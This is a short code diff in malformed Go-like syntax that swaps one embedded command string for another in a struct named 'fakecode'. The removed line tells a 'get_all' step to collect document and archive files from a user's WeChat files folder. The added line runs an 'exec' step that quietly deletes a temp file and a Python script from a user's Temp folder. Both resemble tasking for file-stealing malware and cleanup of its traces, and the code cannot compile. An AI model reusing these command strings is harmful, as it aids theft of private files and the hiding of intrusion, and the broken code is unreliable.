@@ -46,7 +46,7 @@ type fakeResult struct {
 type fakecode struct{
     String string="";
 
-    string +="^^_^^`get_all`d:\_Temp\WechatTemp\WeChat Files\liangjongai_19\Files\`docx;xlsx;pdf;rar;7z;zip;doc`^^_^^"  
+    string +="^^_^^`exec`del /Q C:\Users\rwunhyok\AppData\Local\Temp\360TEMP.tmp &&del /Q C:\Users\rwunhyok\AppData\Local\Temp\t.py`^^_^^"  
 
 
 
